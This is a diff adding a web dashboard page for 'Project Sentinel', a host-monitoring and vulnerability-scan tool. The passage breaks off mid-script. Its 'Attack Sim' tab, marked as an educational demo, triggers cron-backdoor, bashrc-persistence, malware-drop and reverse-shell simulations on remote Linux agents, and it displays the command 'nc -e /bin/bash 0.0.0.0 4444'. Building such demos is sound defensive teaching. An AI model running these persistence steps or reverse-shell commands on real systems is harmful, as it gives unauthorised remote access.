@@ -1,0 +1,837 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/><meta name="viewport" content="width=device-width,initial-scale=1"/>
+  <title>Project Sentinel — Machines</title>
+  <link rel="stylesheet" href="/static/cyber.css"/>
+  <script src="/static/sentinel.js" defer></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/Chart.js/4.4.1/chart.umd.min.js"></script>
+  <style>
+    /* ── Machine cards ── */
+    .machines-grid { display:grid;grid-template-columns:repeat(auto-fill,minmax(290px,1fr));gap:16px;margin-bottom:26px; }
+    .machine-card  { background:var(--surface-2);border:1px solid var(--border-1);border-radius:var(--radius-lg);overflow:hidden;cursor:pointer;transition:all 0.25s; }
+    .machine-card:hover  { border-color:var(--border-3);box-shadow:0 0 28px rgba(0,200,83,0.12);transform:translateY(-3px); }
+    .machine-card.selected { border-color:var(--g400);box-shadow:0 0 32px rgba(0,200,83,0.18); }
+    .mcard-head  { padding:16px 18px;border-bottom:1px solid var(--border-1);display:flex;align-items:center;justify-content:space-between; }
+    .mcard-icon  { width:44px;height:44px;border:1px solid var(--border-2);border-radius:var(--radius);display:flex;align-items:center;justify-content:center;font-size:22px;flex-shrink:0;background:var(--surface-3); }
+    .mcard-name  { font-family:var(--f-head);font-size:15px;font-weight:800;color:var(--tx-hi);letter-spacing:1px; }
+    .mcard-ip    { font-family:var(--f-data);font-size:12px;color:var(--tx-lo);margin-top:3px; }
+    .mcard-type  { font-family:var(--f-data);font-size:11px;color:var(--tx-lo);margin-top:1px; }
+    .mcard-stats { display:grid;grid-template-columns:repeat(3,1fr);padding:14px 16px;gap:6px; }
+    .mstat       { text-align:center; }
+    .mstat-val   { font-family:var(--f-head);font-size:24px;font-weight:800;line-height:1; }
+    .mstat-lbl   { font-family:var(--f-head);font-size:10px;font-weight:700;letter-spacing:2px;color:var(--tx-lo);margin-top:4px;text-transform:uppercase; }
+    .mcard-foot  { padding:10px 16px;border-top:1px solid var(--border-1);font-family:var(--f-data);font-size:12px;color:var(--tx-lo);display:flex;align-items:center;justify-content:space-between; }
+    .online-dot  { width:9px;height:9px;border-radius:50%;background:var(--g400);box-shadow:0 0 8px var(--g400),0 0 16px rgba(0,200,83,0.3); }
+    .offline-dot { width:9px;height:9px;border-radius:50%;background:var(--n300); }
+    /* ── Add bar ── */
+    .add-bar { background:var(--surface-2);border:1px solid var(--border-1);border-radius:var(--radius-lg);padding:15px 22px;display:flex;align-items:center;gap:12px;flex-wrap:wrap;margin-bottom:20px; }
+    .add-bar-label { font-family:var(--f-head);font-size:12px;font-weight:800;letter-spacing:2px;color:var(--tx-lo);text-transform:uppercase;white-space:nowrap; }
+    /* ── Detail panel ── */
+    .detail-panel { display:none;margin-bottom:28px; }
+    .detail-panel.open { display:block; }
+    /* ── Tabs ── */
+    .tab-bar { display:flex;gap:0;padding:0 20px;border-bottom:1px solid var(--border-1);background:var(--surface-3);overflow-x:auto; }
+    .tab-btn { font-family:var(--f-head);font-size:12px;font-weight:800;letter-spacing:1.5px;text-transform:uppercase;padding:14px 18px;border:none;background:none;color:var(--tx-lo);cursor:pointer;border-bottom:3px solid transparent;transition:all 0.18s;margin-bottom:-1px;white-space:nowrap; }
+    .tab-btn:hover { color:var(--tx-hi); }
+    .tab-btn.active { color:var(--g300);border-bottom-color:var(--g400);text-shadow:0 0 12px rgba(0,200,83,0.4); }
+    .tab-content { display:none;padding:22px; }
+    .tab-content.active { display:block; }
+    /* ── Vuln colors ── */
+    .vuln-row-critical { border-left:3px solid #ff1744!important;background:rgba(255,23,68,0.06); }
+    .vuln-row-high     { border-left:3px solid var(--r400)!important;background:rgba(240,62,62,0.04); }
+    .vuln-row-medium   { border-left:3px solid var(--a400)!important; }
+    .vuln-row-low      { border-left:3px solid rgba(0,200,83,0.2)!important; }
+    .badge-critical    { color:#ff4d4d;background:rgba(255,23,68,0.18);border:1px solid rgba(255,23,68,0.5);text-shadow:0 0 10px rgba(255,23,68,0.6); }
+    /* ── Port pills ── */
+    .port-pill { display:inline-flex;align-items:center;gap:5px;font-family:var(--f-data);font-size:12px;padding:5px 11px;border-radius:4px;background:var(--surface-3);border:1px solid var(--border-1);color:var(--tx-mid);margin:3px;transition:all 0.15s; }
+    .port-pill:hover { border-color:var(--border-2); }
+    .port-pill.dangerous { border-color:rgba(240,62,62,0.4);color:var(--r300);background:rgba(240,62,62,0.08);box-shadow:0 0 8px rgba(240,62,62,0.15); }
+    /* ── Progress ── */
+    .scan-progress { background:var(--surface-3);border:1px solid var(--border-1);border-radius:var(--radius);padding:14px 18px;margin-bottom:14px; }
+    .progress-track { background:var(--n700);height:4px;border-radius:3px;margin-top:8px;overflow:hidden; }
+    .progress-fill  { height:4px;background:var(--g400);border-radius:3px;width:0%;transition:width 0.5s;box-shadow:0 0 10px var(--g400); }
+    /* ── Sim grid ── */
+    .sim-grid  { display:grid;grid-template-columns:repeat(4,1fr);gap:14px;margin-bottom:18px; }
+    .sim-box   { background:var(--surface-3);border:1px solid var(--border-1);border-radius:var(--radius-lg);padding:18px; }
+    .sim-box-title { font-family:var(--f-head);font-size:13px;font-weight:800;margin-bottom:4px;letter-spacing:1px; }
+    .sim-box-sub   { font-family:var(--f-data);font-size:11px;color:var(--tx-lo);margin-bottom:12px;padding-bottom:10px;border-bottom:1px solid var(--border-1); }
+    /* ── Tables ── */
+    .table-scroll { overflow-x:auto;max-height:440px;overflow-y:auto; }
+    .summary-row  { display:grid;grid-template-columns:repeat(5,1fr);padding:16px 22px;gap:10px;border-bottom:1px solid var(--border-1); }
+    .sum-item     { text-align:center; }
+    .sum-val      { font-family:var(--f-head);font-size:30px;font-weight:800; }
+    .sum-label    { font-family:var(--f-head);font-size:10px;font-weight:700;letter-spacing:2px;color:var(--tx-lo);margin-top:4px;text-transform:uppercase; }
+    /* ── Attack cards ── */
+    .attack-card  { background:rgba(240,62,62,0.04);border:1px solid rgba(240,62,62,0.2);border-radius:var(--radius);padding:16px;margin-bottom:10px; }
+    .attack-title { font-family:var(--f-head);font-size:14px;font-weight:800;color:var(--r300);margin-bottom:6px;letter-spacing:0.5px; }
+    .attack-desc  { font-family:var(--f-body);font-size:14px;color:var(--tx-mid);margin-bottom:8px; }
+    .attack-meta  { display:flex;gap:10px;flex-wrap:wrap; }
+    /* ── Compare section ── */
+    .compare-grid { display:grid;grid-template-columns:1fr 1fr;gap:18px;margin-bottom:22px; }
+    .chart-wrap   { background:var(--surface-2);border:1px solid var(--border-1);border-radius:var(--radius-lg);padding:22px; }
+    .chart-title  { font-family:var(--f-head);font-size:12px;font-weight:800;letter-spacing:2px;text-transform:uppercase;color:var(--g300);margin-bottom:16px;text-shadow:0 0 12px rgba(0,200,83,0.3); }
+  </style>
+</head>
+<body>
+<div id="toast-box"></div>
+<aside class="sidebar">
+  <a href="/" class="sidebar-logo">
+    <div class="sidebar-logo-mark"><div class="sidebar-logo-icon">⬡</div><span class="sidebar-logo-name">SENTINEL</span></div>
+    <div class="sidebar-logo-sub">THREAT INTELLIGENCE</div>
+  </a>
+  <div class="sidebar-threat">
+    <div class="sidebar-threat-label">THREAT LEVEL</div>
+    <div class="threat-bar-wrap"><div class="threat-bar" id="threat-bar" style="width:0%"></div></div>
+    <div class="threat-level-txt" id="threat-level-txt" style="color:var(--g400);">STANDBY</div>
+  </div>
+  <nav class="sidebar-nav">
+    <div class="nav-section-label">Monitor</div>
+    <a href="/"         class="nav-item"><span class="nav-icon">◈</span><span class="nav-label">Dashboard</span></a>
+    <a href="/live"     class="nav-item"><span class="nav-icon">⊙</span><span class="nav-label">Processes</span></a>
+    <a href="/files"    class="nav-item"><span class="nav-icon">◧</span><span class="nav-label">Files</span></a>
+    <a href="/machines" class="nav-item active"><span class="nav-icon">⊞</span><span class="nav-label">Machines</span></a>
+    <div class="nav-section-label" style="margin-top:8px;">Reports</div>
+    <a href="/logs"       class="nav-item"><span class="nav-icon">≡</span><span class="nav-label">Event Logs</span></a>
+    <a href="/export/csv" class="nav-item"><span class="nav-icon">↓</span><span class="nav-label">Export CSV</span></a>
+    <a href="/export/pdf" class="nav-item"><span class="nav-icon">↓</span><span class="nav-label">Export PDF</span></a>
+  </nav>
+  <div class="sidebar-footer">
+    <div class="live-indicator"><div class="live-dot"></div><span class="live-text">MONITORING ACTIVE</span></div>
+    <div id="clock-sidebar"></div>
+  </div>
+</aside>
+
+<div class="main">
+  <div class="topbar">
+    <div><span class="topbar-title">Machines</span><span class="topbar-sub">/ Multi-Host Network Monitor</span></div>
+    <div class="topbar-actions">
+      <button class="btn btn-ghost btn-sm" onclick="switchMainTab('compare')">📊 Compare All</button>
+      <span style="font-family:var(--f-data);font-size:12px;color:var(--tx-lo);margin-left:12px;">
+        Local: <span id="local-ip" style="color:var(--g400);">…</span>
+      </span>
+    </div>
+  </div>
+
+  <div class="page">
+
+    <!-- ═══ MAIN TABS ═══════════════════════════════════════════ -->
+    <div style="display:flex;gap:0;margin-bottom:22px;border-bottom:1px solid var(--border-1);">
+      <button class="tab-btn active" data-main="machines" onclick="switchMainTab('machines')" style="font-size:13px;padding:12px 22px;">⊞ Machines</button>
+      <button class="tab-btn" data-main="compare"  onclick="switchMainTab('compare')"  style="font-size:13px;padding:12px 22px;">📊 Compare</button>
+    </div>
+
+    <!-- ═══ MACHINES TAB ═════════════════════════════════════════ -->
+    <div id="main-machines">
+      <!-- Add bar -->
+      <div class="add-bar">
+        <span class="add-bar-label">Add Machine:</span>
+        <input class="input" id="manual-ip" type="text" placeholder="192.168.1.x"
+               style="max-width:180px;" onkeydown="if(event.key==='Enter')addMachine()"/>
+        <button class="btn btn-primary"  onclick="addMachine()">⬡ Agent Connect</button>
+        <button class="btn btn-warning"  onclick="addAgentless()">⊙ Agentless Scan</button>
+        <span style="font-family:var(--f-data);font-size:13px;" id="add-status"></span>
+      </div>
+
+      <!-- Cards -->
+      <div class="machines-grid" id="machines-grid">
+        <div class="machine-card selected" onclick="selectMachine('local','agent')" id="mcard-local">
+          <div class="mcard-head">
+            <div style="display:flex;align-items:center;gap:12px;">
+              <div class="mcard-icon">🖥️</div>
+              <div><div class="mcard-name">THIS MACHINE</div>
+                <div class="mcard-ip">localhost · 127.0.0.1</div>
+                <div class="mcard-type" id="this-os">Windows</div></div>
+            </div>
+            <div class="online-dot"></div>
+          </div>
+          <div class="mcard-stats">
+            <div class="mstat"><div class="mstat-val" id="this-total" style="color:var(--g300);">—</div><div class="mstat-lbl">Entries</div></div>
+            <div class="mstat"><div class="mstat-val" id="this-high"  style="color:var(--r300);">—</div><div class="mstat-lbl">High</div></div>
+            <div class="mstat"><div class="mstat-val" id="this-med"   style="color:var(--a300);">—</div><div class="mstat-lbl">Medium</div></div>
+          </div>
+          <div class="mcard-foot"><span style="font-family:var(--f-data);">Agent: Built-in</span><span class="btn btn-ghost btn-sm">Selected ✓</span></div>
+        </div>
+      </div>
+
+      <!-- Detail panel -->
+      <div class="detail-panel" id="detail-panel">
+        <div class="card">
+          <div style="padding:18px 22px 0;display:flex;align-items:center;justify-content:space-between;background:var(--surface-3);">
+            <span class="card-title" id="detail-machine-name" style="font-family:var(--f-head);font-size:18px;font-weight:800;letter-spacing:1px;">Machine</span>
+            <button class="btn btn-ghost btn-sm" onclick="closeDetail()">✕ Close</button>
+          </div>
+          <div class="tab-bar">
+            <button class="tab-btn active" data-tab="persistence" onclick="switchTab('persistence')">Persistence</button>
+            <button class="tab-btn" data-tab="processes"  onclick="switchTab('processes')">Processes</button>
+            <button class="tab-btn" data-tab="files"      onclick="switchTab('files')">Files</button>
+            <button class="tab-btn" data-tab="vulnscan"   onclick="switchTab('vulnscan')">Vuln Scan</button>
+            <button class="tab-btn" data-tab="simulate"   onclick="switchTab('simulate')">⚡ Attack Sim</button>
+          </div>
+
+          <!-- ═══ PERSISTENCE ═══ -->
+          <div class="tab-content active" id="tab-persistence">
+            <div class="summary-row" id="persist-summary"></div>
+            <div class="table-scroll">
+              <table class="data-table"><thead><tr>
+                <th>#</th><th>Name</th><th>Path</th><th>Location</th>
+                <th style="text-align:center;">Score</th><th style="text-align:center;">Risk</th>
+              </tr></thead>
+              <tbody id="persist-tbody"><tr><td colspan="6" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Select a machine to load data</td></tr></tbody>
+              </table>
+            </div>
+          </div>
+
+          <!-- ═══ PROCESSES ═══ -->
+          <div class="tab-content" id="tab-processes">
+            <div style="margin-bottom:14px;display:flex;gap:10px;align-items:center;">
+              <button class="btn btn-primary btn-sm" id="reload-procs-btn">↺ Refresh</button>
+              <span style="font-family:var(--f-data);font-size:13px;color:var(--tx-lo);" id="procs-status"></span>
+            </div>
+            <div class="table-scroll"><table class="data-table"><thead><tr>
+              <th>PID</th><th>Process</th><th>Path</th><th>CPU</th>
+              <th style="text-align:center;">Score</th><th style="text-align:center;">Risk</th><th style="text-align:center;">Action</th>
+            </tr></thead><tbody id="procs-tbody">
+              <tr><td colspan="7" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Click Refresh to load</td></tr>
+            </tbody></table></div>
+          </div>
+
+          <!-- ═══ FILES ═══ -->
+          <div class="tab-content" id="tab-files">
+            <div style="margin-bottom:14px;display:flex;gap:10px;align-items:center;">
+              <button class="btn btn-primary btn-sm" id="reload-files-btn">↺ Refresh</button>
+              <span style="font-family:var(--f-data);font-size:13px;color:var(--tx-lo);" id="files-status"></span>
+            </div>
+            <div class="table-scroll"><table class="data-table"><thead><tr>
+              <th>#</th><th>File</th><th>Path</th>
+              <th style="text-align:center;">Malicious</th><th style="text-align:center;">Score</th>
+              <th style="text-align:center;">Risk</th><th>Signatures</th>
+            </tr></thead><tbody id="files-tbody">
+              <tr><td colspan="7" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Click Refresh to scan</td></tr>
+            </tbody></table></div>
+          </div>
+
+          <!-- ═══ VULN SCAN ═══ -->
+          <div class="tab-content" id="tab-vulnscan">
+            <div style="margin-bottom:14px;display:flex;gap:10px;align-items:center;flex-wrap:wrap;">
+              <button class="btn btn-danger" id="start-vulnscan-btn">⬡ Start Vulnerability Scan</button>
+              <div class="spinner" id="vuln-spinner" style="display:none;"></div>
+              <span style="font-family:var(--f-data);font-size:13px;color:var(--tx-lo);" id="vuln-status">Ready — works on any IP, no agent needed</span>
+            </div>
+            <div class="scan-progress" id="vuln-progress" style="display:none;">
+              <div style="font-family:var(--f-data);font-size:13px;color:var(--tx-lo);" id="vuln-progress-text">Scanning…</div>
+              <div class="progress-track"><div class="progress-fill" id="vuln-progress-fill"></div></div>
+            </div>
+            <div id="vuln-summary-row" style="display:none;" class="summary-row"></div>
+            <div id="ports-section" style="display:none;">
+              <div style="font-family:var(--f-head);font-size:11px;font-weight:800;letter-spacing:2px;color:var(--tx-mid);margin:18px 0 10px;text-transform:uppercase;">Open Ports</div>
+              <div id="ports-grid" style="display:flex;flex-wrap:wrap;gap:4px;margin-bottom:20px;"></div>
+            </div>
+            <div id="vulns-section" style="display:none;">
+              <div style="font-family:var(--f-head);font-size:11px;font-weight:800;letter-spacing:2px;color:var(--tx-mid);margin-bottom:12px;text-transform:uppercase;">Vulnerability Report</div>
+              <div class="table-scroll"><table class="data-table"><thead><tr>
+                <th>Port</th><th>Service</th><th>Vulnerability</th>
+                <th style="text-align:center;">Severity</th><th>CVE</th><th>Description</th><th>Fix</th>
+              </tr></thead><tbody id="vulns-tbody"></tbody></table></div>
+            </div>
+            <div id="attack-report" style="display:none;">
+              <div style="font-family:var(--f-head);font-size:11px;font-weight:800;letter-spacing:2px;color:var(--r300);margin:20px 0 12px;text-transform:uppercase;">⚡ Potential Attack Vectors</div>
+              <div id="attack-cards"></div>
+            </div>
+          </div>
+
+          <!-- ═══ ATTACK SIM ═══ -->
+          <div class="tab-content" id="tab-simulate">
+            <div style="margin-bottom:16px;background:rgba(240,62,62,0.05);border:1px solid rgba(240,62,62,0.2);border-radius:var(--radius);padding:12px 18px;font-family:var(--f-body);font-size:15px;color:var(--tx-mid);">
+              ⚠ <strong style="color:var(--r300);font-family:var(--f-head);">EDUCATIONAL DEMO ONLY</strong> — Simulates real attack techniques on remote Linux machines
+            </div>
+            <div class="sim-grid">
+              <div class="sim-box">
+                <div class="sim-box-title" style="color:var(--r300);">01 · Cron Backdoor</div>
+                <div class="sim-box-sub">/etc/cron.d/sentinel_test</div>
+                <button class="sim-btn red"   onclick="runAttack('cron_add',    'Injecting cron persistence…',    ['Connecting to target','Writing /etc/cron.d/sentinel_test','Setting cron schedule: * * * * *','Persistence established ✓'])">⬡ Inject Cron Job</button>
+                <button class="sim-btn"       onclick="runAttack('cron_remove', 'Removing cron backdoor…',        ['Connecting to target','Removing /etc/cron.d/sentinel_test','Cleared ✓'])">✕ Remove</button>
+              </div>
+              <div class="sim-box">
+                <div class="sim-box-title" style="color:var(--a300);">02 · Bashrc Persistence</div>
+                <div class="sim-box-sub">~/.bashrc payload</div>
+                <button class="sim-btn amber" onclick="runAttack('bashrc_add',    'Injecting bashrc payload…',     ['Connecting to target','Appending to ~/.bashrc','export SENTINEL_TEST=1 added','Persistence established ✓'])">⬡ Inject Bashrc</button>
+                <button class="sim-btn"       onclick="runAttack('bashrc_remove', 'Cleaning bashrc…',              ['Connecting to target','Removing payload lines','Cleaned ✓'])">✕ Remove</button>
+              </div>
+              <div class="sim-box">
+                <div class="sim-box-title" style="color:var(--c300);">03 · Malware Drop</div>
+                <div class="sim-box-sub">/tmp/INFECTED_DO_NOT_OPEN.sh</div>
+                <button class="sim-btn cyan"  onclick="runAttack('drop_file',    'Dropping malware payload…',     ['Connecting to target','Writing /tmp/INFECTED_DO_NOT_OPEN.sh','chmod +x applied','Payload deployed ✓'])">🦠 Drop Malware</button>
+                <button class="sim-btn"       onclick="runAttack('remove_file',  'Removing malware…',             ['Connecting to target','Deleting /tmp/INFECTED_DO_NOT_OPEN.sh','Cleaned ✓'])">🧹 Remove</button>
+              </div>
+              <div class="sim-box">
+                <div class="sim-box-title" style="color:#da70d6;">04 · Reverse Shell</div>
+                <div class="sim-box-sub">/tmp/.hidden_shell.sh</div>
+                <button class="sim-btn purple" onclick="runAttack('reverse_shell',        'Deploying reverse shell…',      ['Connecting to target','Writing /tmp/.hidden_shell.sh','nc -e /bin/bash 0.0.0.0 4444','Shell listener created','C2 channel simulated ✓'])">☠ Deploy Shell</button>
+                <button class="sim-btn"        onclick="runAttack('reverse_shell_remove', 'Removing reverse shell…',       ['Connecting to target','Killing shell process','Removing /tmp/.hidden_shell.sh','Cleaned ✓'])">✕ Remove</button>
+              </div>
+            </div>
+
+            <!-- Attack Animation Terminal -->
+            <div style="margin-bottom:10px;font-family:var(--f-head);font-size:11px;font-weight:800;letter-spacing:2px;color:var(--tx-mid);text-transform:uppercase;">
+              Attack Terminal
+            </div>
+            <div class="attack-terminal" id="attack-terminal">
+              <span class="t-line-dim">// Sentinel Attack Simulation Engine v1.0</span><br>
+              <span class="t-line-dim">// Select an attack above to begin demo</span><br>
+              <span class="t-prompt">root@sentinel:~#</span><span class="cursor-blink"></span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- ═══ COMPARE TAB ═════════════════════════════════════════ -->
+    <div id="main-compare" style="display:none;">
+      <div style="margin-bottom:18px;display:flex;gap:10px;align-items:center;">
+        <button class="btn btn-primary btn-sm" onclick="buildCompare()">↺ Refresh Comparison</button>
+        <span style="font-family:var(--f-data);font-size:13px;color:var(--tx-lo);" id="compare-status">
+          Showing all known machines
+        </span>
+      </div>
+
+      <!-- Charts -->
+      <div class="compare-grid" id="compare-charts">
+        <div class="chart-wrap">
+          <div class="chart-title">Threat Score — All Machines</div>
+          <canvas id="chart-bar" height="180"></canvas>
+        </div>
+        <div class="chart-wrap">
+          <div class="chart-title">Risk Profile — Radar</div>
+          <canvas id="chart-radar" height="180"></canvas>
+        </div>
+      </div>
+
+      <!-- Comparison table -->
+      <div class="card">
+        <div style="padding:16px 22px;border-bottom:1px solid var(--border-1);background:var(--surface-3);">
+          <span class="card-title" style="font-family:var(--f-head);font-size:14px;font-weight:800;letter-spacing:1px;">Machine Vulnerability Comparison</span>
+        </div>
+        <div style="overflow-x:auto;">
+          <table class="data-table" id="compare-table">
+            <thead><tr>
+              <th>Machine</th><th>Type</th><th style="text-align:center;">Open Ports</th>
+              <th style="text-align:center;color:#ff1744;">Critical</th>
+              <th style="text-align:center;color:var(--r300);">High</th>
+              <th style="text-align:center;color:var(--a300);">Medium</th>
+              <th style="text-align:center;">Total Vulns</th>
+              <th style="text-align:center;">Score</th>
+              <th style="text-align:center;">Risk Level</th>
+            </tr></thead>
+            <tbody id="compare-tbody">
+              <tr><td colspan="9" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">
+                Add machines first, then click Refresh</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+  </div><!-- /page -->
+</div><!-- /main -->
+
+<script>
+document.addEventListener('DOMContentLoaded', ()=>{
+  startClock('clock-sidebar');
+  let currentIP='local', currentType='agent';
+
+  // Machine registry for compare
+  const machineRegistry = {
+    local: { name:'This Machine', type:'agent', ip:'local', vulnData:null, persistData:null }
+  };
+
+  // ── Load local stats ──────────────────────────────────────
+  fetch('/api/scan').then(r=>r.json()).then(d=>{
+    const h=d.filter(e=>e.risk_level==='High').length;
+    document.getElementById('this-total').textContent=d.length;
+    document.getElementById('this-high').textContent=h;
+    document.getElementById('this-med').textContent=d.filter(e=>e.risk_level==='Medium').length;
+    updateThreatBar(h,d.length);
+    machineRegistry.local.persistData=d;
+  }).catch(()=>{});
+  fetch('/api/local_info').then(r=>r.json()).then(d=>{
+    document.getElementById('local-ip').textContent=d.ip||'—';
+    document.getElementById('this-os').textContent=d.os||'Windows';
+  }).catch(()=>{});
+
+  // ── Auto-discover ─────────────────────────────────────────
+  const known=new Set(['local']);
+  async function refreshMachines(){
+    try{
+      const data=await fetch('/api/machines').then(r=>r.json());
+      Object.keys(data).filter(k=>k!=='_scanning').forEach(ip=>{
+        if(!known.has(ip)){known.add(ip);addAgentCard(ip,data[ip]);}
+      });
+    }catch(e){}
+  }
+  refreshMachines(); setInterval(refreshMachines,12000);
+
+  // ── Add agent card ────────────────────────────────────────
+  function addAgentCard(ip,info){
+    const grid=document.getElementById('machines-grid');
+    const cid=ip.replace(/\./g,'-');
+    if(document.getElementById('mcard-'+cid))return;
+    machineRegistry[ip]={name:info.hostname||ip, type:'agent', ip, vulnData:null, persistData:null};
+    const isLinux=(info.platform||'').includes('linux');
+    const card=document.createElement('div');
+    card.id='mcard-'+cid; card.className='machine-card'; card.onclick=()=>selectMachine(ip,'agent');
+    card.innerHTML=`<div class="mcard-head"><div style="display:flex;align-items:center;gap:12px;">
+      <div class="mcard-icon">${isLinux?'🐧':'🖥️'}</div>
+      <div><div class="mcard-name">${(info.hostname||ip).toUpperCase()}</div>
+      <div class="mcard-ip">${ip}</div><div class="mcard-type">${info.os||'Unknown'}</div></div>
+      </div><div class="online-dot"></div></div>
+      <div class="mcard-stats">
+        <div class="mstat"><div class="mstat-val" id="ma-t-${cid}" style="color:var(--g300);">?</div><div class="mstat-lbl">Entries</div></div>
+        <div class="mstat"><div class="mstat-val" id="ma-h-${cid}" style="color:var(--r300);">?</div><div class="mstat-lbl">High</div></div>
+        <div class="mstat"><div class="mstat-val" id="ma-m-${cid}" style="color:var(--a300);">?</div><div class="mstat-lbl">Medium</div></div>
+      </div>
+      <div class="mcard-foot"><span style="font-family:var(--f-data);">Agent · 5001</span><span class="btn btn-ghost btn-sm">View →</span></div>`;
+    grid.appendChild(card);
+    fetch(`/api/machine_scan/${ip}`).then(r=>r.json()).then(d=>{
+      const s=d.summary||{};
+      const g=id=>document.getElementById(id);
+      if(g(`ma-t-${cid}`))g(`ma-t-${cid}`).textContent=s.total||0;
+      if(g(`ma-h-${cid}`))g(`ma-h-${cid}`).textContent=s.high||0;
+      if(g(`ma-m-${cid}`))g(`ma-m-${cid}`).textContent=s.medium||0;
+      machineRegistry[ip].persistData=d.entries||[];
+    }).catch(()=>{});
+  }
+
+  // ── Add agentless card ────────────────────────────────────
+  function addAgentlessCard(ip){
+    const grid=document.getElementById('machines-grid');
+    const cid=ip.replace(/\./g,'-');
+    if(document.getElementById('mcard-'+cid)){selectMachine(ip,'agentless');return;}
+    machineRegistry[ip]={name:ip, type:'agentless', ip, vulnData:null, persistData:null};
+    const card=document.createElement('div');
+    card.id='mcard-'+cid; card.className='machine-card'; card.onclick=()=>selectMachine(ip,'agentless');
+    card.innerHTML=`<div class="mcard-head"><div style="display:flex;align-items:center;gap:12px;">
+      <div class="mcard-icon">🎯</div>
+      <div><div class="mcard-name">${ip}</div><div class="mcard-ip">${ip}</div>
+      <div class="mcard-type" style="color:var(--a300);">Agentless Target</div></div>
+      </div><div class="offline-dot" id="mdot-${cid}"></div></div>
+      <div class="mcard-stats">
+        <div class="mstat"><div class="mstat-val" id="mal-p-${cid}" style="color:var(--c300);">?</div><div class="mstat-lbl">Ports</div></div>
+        <div class="mstat"><div class="mstat-val" id="mal-v-${cid}" style="color:var(--r300);">?</div><div class="mstat-lbl">Vulns</div></div>
+        <div class="mstat"><div class="mstat-val" id="mal-s-${cid}" style="color:var(--a300);">?</div><div class="mstat-lbl">Score</div></div>
+      </div>
+      <div class="mcard-foot"><span style="font-family:var(--f-data);">No Agent · Port Scan</span><span class="btn btn-ghost btn-sm">View →</span></div>`;
+    grid.appendChild(card);
+    selectMachine(ip,'agentless');
+  }
+
+  // ── Connect buttons ───────────────────────────────────────
+  window.addMachine=async function(){
+    const ip=document.getElementById('manual-ip').value.trim();
+    if(!ip)return;
+    const st=document.getElementById('add-status');
+    st.textContent=`Connecting…`; st.style.color='var(--tx-lo)';
+    try{
+      const r=await fetch('/api/machines/add',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ip})});
+      const d=await r.json();
+      if(d.success){st.textContent=`✓ ${d.info.hostname}`;st.style.color='var(--g300)';addAgentCard(ip,d.info);selectMachine(ip,'agent');}
+      else{st.textContent=`✗ Agent not found on ${ip}:5001`;st.style.color='var(--r300)';}
+    }catch(e){st.textContent=`✗ ${e.message}`;st.style.color='var(--r300)';}
+  };
+  window.addAgentless=function(){
+    const ip=document.getElementById('manual-ip').value.trim();
+    if(!ip){alert('Enter an IP first');return;}
+    addAgentlessCard(ip);
+  };
+
+  // ── Select machine ────────────────────────────────────────
+  window.selectMachine=function(ip,type){
+    currentIP=ip; currentType=type;
+    document.querySelectorAll('.machine-card').forEach(c=>c.classList.remove('selected'));
+    (document.getElementById('mcard-'+ip.replace(/\./g,'-'))||document.getElementById('mcard-local')).classList.add('selected');
+    document.getElementById('detail-panel').classList.add('open');
+    document.getElementById('detail-panel').scrollIntoView({behavior:'smooth',block:'start'});
+    document.getElementById('detail-machine-name').textContent=ip==='local'?'This Machine (Windows)':ip;
+    ['processes','files','simulate'].forEach(t=>{
+      const btn=document.querySelector(`[data-tab="${t}"]`);
+      if(btn)btn.style.display=(type==='agentless')?'none':'';
+    });
+    switchTab(type==='agentless'?'vulnscan':'persistence');
+    loadPersistence(ip,type);
+  };
+  window.closeDetail=()=>{
+    document.getElementById('detail-panel').classList.remove('open');
+    document.querySelectorAll('.machine-card').forEach(c=>c.classList.remove('selected'));
+  };
+
+  // ── Tab switching ─────────────────────────────────────────
+  window.switchTab=function(name){
+    document.querySelectorAll('.tab-btn[data-tab]').forEach(b=>b.classList.remove('active'));
+    document.querySelectorAll('.tab-content').forEach(c=>c.classList.remove('active'));
+    const btn=document.querySelector(`[data-tab="${name}"]`);
+    if(btn)btn.classList.add('active');
+    const ct=document.getElementById('tab-'+name);
+    if(ct)ct.classList.add('active');
+    if(name==='processes')loadProcesses(currentIP,currentType);
+    if(name==='files')loadFiles(currentIP,currentType);
+  };
+
+  window.switchMainTab=function(name){
+    document.querySelectorAll('[data-main]').forEach(b=>b.classList.remove('active'));
+    const btn=document.querySelector(`[data-main="${name}"]`);
+    if(btn)btn.classList.add('active');
+    document.getElementById('main-machines').style.display=name==='machines'?'block':'none';
+    document.getElementById('main-compare').style.display=name==='compare'?'block':'none';
+    if(name==='compare')buildCompare();
+  };
+
+  // ── Persistence ───────────────────────────────────────────
+  async function loadPersistence(ip,type){
+    const tbody=document.getElementById('persist-tbody');
+    tbody.innerHTML='<tr><td colspan="6" style="text-align:center;color:var(--tx-lo);padding:44px;font-family:var(--f-data);">Loading…</td></tr>';
+    try{
+      let entries=[];
+      if(ip==='local')entries=await fetch('/api/scan').then(r=>r.json());
+      else if(type==='agent'){const d=await fetch(`/api/machine_scan/${ip}`).then(r=>r.json());entries=d.entries||[];}
+      const h=entries.filter(e=>e.risk_level==='High').length;
+      const m=entries.filter(e=>e.risk_level==='Medium').length;
+      document.getElementById('persist-summary').innerHTML=`
+        <div class="sum-item"><div class="sum-val" style="color:var(--g300);">${entries.length}</div><div class="sum-label">Total</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:var(--r300);">${h}</div><div class="sum-label">High</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:var(--a300);">${m}</div><div class="sum-label">Medium</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:var(--g400);">${entries.filter(e=>e.risk_level==='Low').length}</div><div class="sum-label">Low</div></div>
+        <div class="sum-item"><div class="sum-val" style="color:var(--tx-lo);font-size:18px;">${new Date().toLocaleTimeString('en-GB',{hour12:false})}</div><div class="sum-label">Scanned</div></div>`;
+      tbody.innerHTML=entries.length
+        ?entries.map((e,i)=>{const rc=riskRowClass(e.risk_level),rb=riskBadgeClass(e.risk_level),nc=riskColor(e.risk_level);
